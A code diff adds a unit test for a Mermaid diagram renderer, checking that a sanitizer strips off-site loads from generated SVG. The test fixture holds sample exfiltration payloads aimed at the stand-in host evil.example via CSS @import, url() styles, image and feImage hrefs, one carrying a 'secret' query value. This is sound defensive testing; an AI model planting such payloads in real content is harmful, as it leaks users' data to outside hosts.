@@ -63,4 +63,26 @@ describe("Mermaid rendering", () => {
     ).toBe("208px");
     expect(preview.querySelector("svg")?.style.maxWidth).toBe("208px");
   });
+
+  it("drops off-site loads from the generated SVG and keeps local references", async () => {
+    render.mockResolvedValue({
+      svg: [
+        '<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink">',
+        "<style>@import url(https://evil.example/i.css); .n{background:url('https://evil.example/s')} .m{marker-end:url(#arrow)}</style>",
+        '<image href="https://evil.example/p.png?d=secret"/>',
+        '<image xlink:href="//evil.example/q.png"/>',
+        '<filter><feImage href="https://evil.example/f"/></filter>',
+        '<rect style="fill:url(https://evil.example/r)" marker-end="url(#arrow)"/>',
+        '<image href="/api/notes/n1/assets?name=a.png"/>',
+        "<text>Safe</text></svg>",
+      ].join(""),
+    });
+
+    const preview = await renderMermaidElement("flowchart LR\nA-->B");
+
+    expect(preview.innerHTML).not.toContain("evil.example");
+    expect(preview.innerHTML).toContain("url(#arrow)");
+    expect(preview.querySelector('image[href^="/api/notes/"]')).not.toBeNull();
+    expect(preview.textContent).toContain("Safe");
+  });
 });
